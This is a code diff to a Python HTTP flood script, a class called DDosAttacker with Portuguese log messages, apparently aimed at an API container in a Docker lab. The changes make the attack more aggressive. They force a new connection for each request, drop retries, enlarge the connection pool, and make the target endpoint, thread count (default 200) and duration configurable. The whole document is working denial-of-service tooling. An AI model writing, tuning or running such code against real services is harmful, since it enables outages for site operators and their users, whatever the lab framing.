@@ -1,3 +1,5 @@
+import os
+import argparse
 import requests
 import threading
 import time
@@ -19,6 +21,13 @@ class DDosAttacker:
         self.duration = duration
         self.request_queue = Queue()
         self.session = requests.Session()
+        adapter = requests.adapters.HTTPAdapter(
+            pool_connections=100,
+            pool_maxsize=100,
+            max_retries=0
+        )
+        self.session.mount('http://', adapter)
+        self.session.mount('https://', adapter)
         self.session.headers.update({
             "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64)",
             "Accept-Language": "en-US,en;q=0.9",
@@ -29,7 +38,9 @@ class DDosAttacker:
         while not self.request_queue.empty():
             try:
                 url = self.request_queue.get()
-                self.session.get(url, timeout=2)
+                # Use new connection instead of session
+                requests.get(url, timeout=2, 
+                            headers={"Connection": "close"})
             except:
                 pass
             finally:
@@ -63,10 +74,20 @@ class DDosAttacker:
         logger.info("✅ Ataque concluído")
 
 if __name__ == "__main__":
-    # Configuração direta (altere conforme necessidade)
-    TARGET = "http://api:5000/api/v1/data"  # Alvo dentro do Docker
-    ATTACK_DURATION = 120                   # 2 minutos
-    THREADS = 200                           # Threads paralelas
-
-    attacker = DDosAttacker(TARGET, THREADS, ATTACK_DURATION)
+    # Read parameters from environment variables or use defaults
+    target_endpoint = os.getenv('TARGET_ENDPOINT', '/api/v1/data')
+    duration = int(os.getenv('ATTACK_DURATION', '120'))
+    threads = int(os.getenv('THREADS', '200'))
+    
+    # Parse command-line arguments (override environment variables)
+    parser = argparse.ArgumentParser()
+    parser.add_argument('--endpoint', default=target_endpoint)
+    parser.add_argument('--duration', type=int, default=duration)
+    parser.add_argument('--threads', type=int, default=threads)
+    args = parser.parse_args()
+    
+    # Build full target URL
+    target_url = f"http://api:5000{args.endpoint}"
+    
+    attacker = DDosAttacker(target_url, args.threads, args.duration)
     attacker.attack()
